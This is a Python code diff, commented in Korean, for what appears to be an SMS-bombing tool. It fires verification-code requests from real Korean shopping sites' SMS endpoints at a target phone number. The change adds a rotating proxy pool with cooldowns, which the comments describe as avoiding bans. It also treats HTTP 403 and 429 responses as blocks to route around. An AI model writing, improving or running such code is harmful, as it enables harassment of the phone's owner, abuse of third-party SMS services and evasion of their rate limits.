@@ -126,7 +126,44 @@ def split_phone(phone):
         "p3": clean[7:]
     }
 
-# 24개 한국 사이트 엔드포인트
+# 프록시 생존 관리를 위한 큐 시스템
+class ProxyPool:
+    def __init__(self, proxies):
+        self.queue = asyncio.Queue()
+        self.stats = {p: {"fails": 0, "cooldown": 0} for p in proxies}
+        for p in proxies:
+            self.queue.put_nowait(p)
+        self.lock = asyncio.Lock()
+
+    async def get(self):
+        while True:
+            proxy = await self.queue.get()
+            async with self.lock:
+                now = asyncio.get_event_loop().time()
+                # 쿨다운 시간이 지났으면 반환
+                if self.stats[proxy]["cooldown"] <= now:
+                    return proxy
+                else:
+                    # 아직 쿨다운 중이면 다시 뒤로 넣고 대기
+                    self.queue.put_nowait(proxy)
+                    await asyncio.sleep(0.5)
+
+    def put(self, proxy, success):
+        self.queue.put_nowait(proxy)
+        asyncio.create_task(self._update_stats(proxy, success))
+
+    async def _update_stats(self, proxy, success):
+        async with self.lock:
+            now = asyncio.get_event_loop().time()
+            if success:
+                self.stats[proxy]["fails"] = 0
+            else:
+                self.stats[proxy]["fails"] += 1
+                # 3번 연속 실패하면 30초 동안 쿨다운 (밴 회피)
+                if self.stats[proxy]["fails"] >= 3:
+                    self.stats[proxy]["cooldown"] = now + 30
+                    self.stats[proxy]["fails"] = 0
+
 ENDPOINTS = [
     {"name": "mimi", "url": "https://www.miminemarket.com/Mypage/SendSmsTokenNum", "method": "POST", "type": "json", "payload": lambda p: {"sc_type": "6", "sc_htel1": p['p1'], "sc_htel2": p['p2'], "sc_htel3": p['p3']}, "success": lambda r, t: r == 200 and '"result":"ok"' in t},
     {"name": "noble", "url": "https://www.nnoble.co.kr/html/_include/send_sms.php", "method": "POST", "type": "form", "payload": lambda p: {"phone": p['dashed'], "type": "join"}, "success": lambda r, t: r == 200},
@@ -159,21 +196,29 @@ ENDPOINTS = [
 async def run_sms(phone, count, proxy_text):
     logs = []
     RUNNING_STATE["sms"] = True
-    sem = asyncio.Semaphore(50) 
     
-    proxies = [p.strip() for p in proxy_text.split('\n') if p.strip()]
+    raw_proxies = [p.strip() for p in proxy_text.split('\n') if p.strip()]
+    pool = ProxyPool(raw_proxies) if raw_proxies else None
+    
+    # 프록시 개수만큼만 동시 요청 허용 (프록시 1개당 1요청 원칙)
+    # 프록시가 없으면 동시 20개 허용
+    sem = asyncio.Semaphore(len(raw_proxies) if raw_proxies else 20)
+    
     p = split_phone(phone)
 
     async def send_one(session, i, ep):
         if not RUNNING_STATE["sms"]: return
         async with sem:
             if not RUNNING_STATE["sms"]: return
+            
+            proxy = None
+            raw_proxy = None
+            if pool:
+                raw_proxy = await pool.get()
+                proxy = f"http://{raw_proxy}" if '@' in raw_proxy else f"http://{raw_proxy}"
+            
+            success = False
             try:
-                proxy = None
-                if proxies:
-                    chosen = random.choice(proxies)
-                    proxy = f"http://{chosen}" if '@' in chosen else f"http://{chosen}"
-                
                 headers = {
                     "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/158.0.0.0 Safari/537.36",
                     "Accept": "application/json, text/plain, */*"
@@ -193,32 +238,40 @@ async def run_sms(phone, count, proxy_text):
                 else:
                     kwargs = {"params": payload}
 
-                # 🔥 타임아웃 8초 -> 3초로 단축 (빨리 실패하고 다음 넘어가게)
                 if ep["method"] == "GET":
-                    async with session.get(url, headers=headers, proxy=proxy, timeout=3, **kwargs) as r:
+                    async with session.get(url, headers=headers, proxy=proxy, timeout=5, **kwargs) as r:
                         status = r.status
-                        raw = await r.read()
-                        text = raw.decode('utf-8', errors='ignore') # 🔥 인코딩 에러 방지
+                        text = (await r.read()).decode('utf-8', errors='ignore')
                 else:
-                    async with session.post(url, headers=headers, proxy=proxy, timeout=3, **kwargs) as r:
+                    async with session.post(url, headers=headers, proxy=proxy, timeout=5, **kwargs) as r:
                         status = r.status
-                        raw = await r.read()
-                        text = raw.decode('utf-8', errors='ignore') # 🔥 인코딩 에러 방지
+                        text = (await r.read()).decode('utf-8', errors='ignore')
 
                 is_success = ep["success"](status, text)
                 
                 if is_success:
                     logs.append(f"[+] {i+1}/{count} [{ep['name']}] 진짜 성공! (문자 확인)")
+                    success = True
                 else:
                     logs.append(f"[-] {i+1} [{ep['name']}] Failed: {status}")
-                    
-            # 🔥 타임아웃 에러는 로그에 안 남기고 조용히 넘어감 (에러창 도배 방지)
+                    # 403, 429(밴)이면 프록시를 쿨다운 시킴
+                    if status in (403, 429):
+                        success = False
+                    else:
+                        success = True # 프록시는 살아있으나 로직상 실패
+                        
             except asyncio.TimeoutError:
-                pass 
+                logs.append(f"[!] {i+1} [{ep['name']}] Timeout (프록시 지연)")
+                success = False
             except Exception as e:
                 logs.append(f"[!] {i+1} [{ep['name']}] Error: {type(e).__name__}")
+                success = False
                 
-            await asyncio.sleep(random.uniform(0.01, 0.03))
+            finally:
+                if pool and raw_proxy:
+                    pool.put(raw_proxy, success)
+                    
+            await asyncio.sleep(random.uniform(0.05, 0.15))
 
     async with aiohttp.ClientSession() as session:
         tasks = [send_one(session, i, random.choice(ENDPOINTS)) for i in range(int(count))]
